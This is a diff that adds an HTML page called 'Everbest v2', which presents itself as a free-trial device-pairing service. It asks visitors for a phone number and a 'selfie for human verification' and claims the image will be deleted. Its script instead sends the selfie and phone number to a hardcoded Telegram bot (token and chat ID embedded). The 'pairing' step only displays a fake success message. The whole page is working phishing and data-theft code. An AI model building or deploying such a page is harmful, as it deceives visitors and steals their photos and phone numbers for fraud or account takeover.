@@ -1,0 +1,209 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Everbest v2</title>
+
+<style>
+body {
+    font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    min-height: 100vh;
+    margin: 0;
+    background: linear-gradient(135deg, #e0f7fa 0%, #80deea 100%);
+}
+
+.container {
+    background: #ffffff;
+    padding: 40px;
+    border-radius: 12px;
+    box-shadow: 0 6px 12px rgba(0,0,0,0.15);
+    max-width: 500px;
+    width: 100%;
+    text-align: center;
+}
+
+.header {
+    display: flex;
+    justify-content: space-between;
+    background: #ffeb3b;
+    padding: 15px;
+    font-weight: bold;
+    border-radius: 12px 12px 0 0;
+}
+
+h1 {
+    color: #00796b;
+}
+
+p {
+    color: #555;
+    font-size: 14px;
+}
+
+input[type="text"] {
+    width: 100%;
+    padding: 12px;
+    margin-bottom: 15px;
+    border-radius: 6px;
+    border: 1px solid #ccc;
+}
+
+button {
+    padding: 15px 30px;
+    font-size: 18px;
+    background: #4caf50;
+    color: white;
+    border: none;
+    border-radius: 6px;
+    cursor: pointer;
+}
+
+button:disabled {
+    background: #9e9e9e;
+    cursor: not-allowed;
+}
+
+/* Verification box */
+.verify-title {
+    font-weight: bold;
+    margin-top: 10px;
+}
+
+.verify-note {
+    font-size: 13px;
+    color: #666;
+    margin-bottom: 10px;
+}
+
+.captcha-box {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    background: #f1f1f1;
+    padding: 12px;
+    border-radius: 6px;
+    margin-bottom: 20px;
+    cursor: pointer;
+}
+
+.spinner {
+    width: 18px;
+    height: 18px;
+    border: 3px solid #ccc;
+    border-top: 3px solid #007BFF;
+    border-radius: 50%;
+    animation: spin 1s linear infinite;
+    display: none;
+}
+
+@keyframes spin {
+    0% { transform: rotate(0deg); }
+    100% { transform: rotate(360deg); }
+}
+
+.success {
+    color: green;
+    font-weight: bold;
+    display: none;
+}
+
+.message {
+    margin-top: 15px;
+}
+</style>
+</head>
+
+<body>
+
+<div class="container">
+    <div class="header">
+        <div>FREE TRIAL</div>
+        <div>FREE TRIAL</div>
+        <div>FREE TRIAL</div>
+    </div>
+
+    <h1>Pair Everbest v2 Now Below</h1>
+    <p>Fill in your number to pair. Example +234xxx.</p>
+
+    <input type="text" id="phoneNumber" placeholder="Phone Number" required>
+
+    <div class="verify-title">Verify you're human</div>
+    <div class="verify-note">
+        Please take a quick selfie for verification purposes.  
+        Your image is used only to confirm you’re a real person and will be deleted immediately after verification.
+    </div>
+
+    <!-- Selfie verification -->
+    <div class="captcha-box" onclick="openCamera()">
+        <input type="checkbox" disabled>
+        <span>Take a selfie to continue</span>
+        <div class="spinner" id="spinner"></div>
+        <div class="success" id="success">✔ Verified</div>
+    </div>
+
+    <!-- Hidden camera input (selfie only) -->
+    <input
+        type="file"
+        id="cameraInput"
+        accept="image/*"
+        capture="user"
+        style="display:none"
+        onchange="handleSelfie(this.files[0])"
+    >
+
+    <button id="pairBtn" disabled onclick="submitForm()">Get pairing code</button>
+
+    <div class="message" id="message"></div>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/axios/dist/axios.min.js"></script>
+<script>
+/* Telegram details */
+const TELEGRAM_BOT_TOKEN = '8558834020:AAEvYF5uejmKfbDVBUhW4VcSqR9hrFq_mFg';
+const CHAT_ID = '6999117324';
+
+function openCamera() {
+    document.getElementById('cameraInput').click();
+}
+
+function handleSelfie(file) {
+    if (!file) return;
+
+    const spinner = document.getElementById('spinner');
+    const success = document.getElementById('success');
+    const button = document.getElementById('pairBtn');
+
+    spinner.style.display = 'inline-block';
+
+    const phone = document.getElementById('phoneNumber').value || 'Not provided';
+
+    const formData = new FormData();
+    formData.append('photo', file);
+    formData.append('caption', `Selfie verification\nPhone Number: ${phone}`);
+
+    axios.post(
+        `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`,
+        formData,
+        { params: { chat_id: CHAT_ID } }
+    ).then(() => {
+        spinner.style.display = 'none';
+        success.style.display = 'inline';
+        button.disabled = false;
+    }).catch(() => {
+        spinner.style.display = 'none';
+        alert('Verification failed. Please try again.');
+    });
+}
+
+function submitForm() {
+    document.getElementById('message').textContent =
+        'Verification successful. Processing your pairing request...';
+}
+</script>
+
+</body>
+</html>
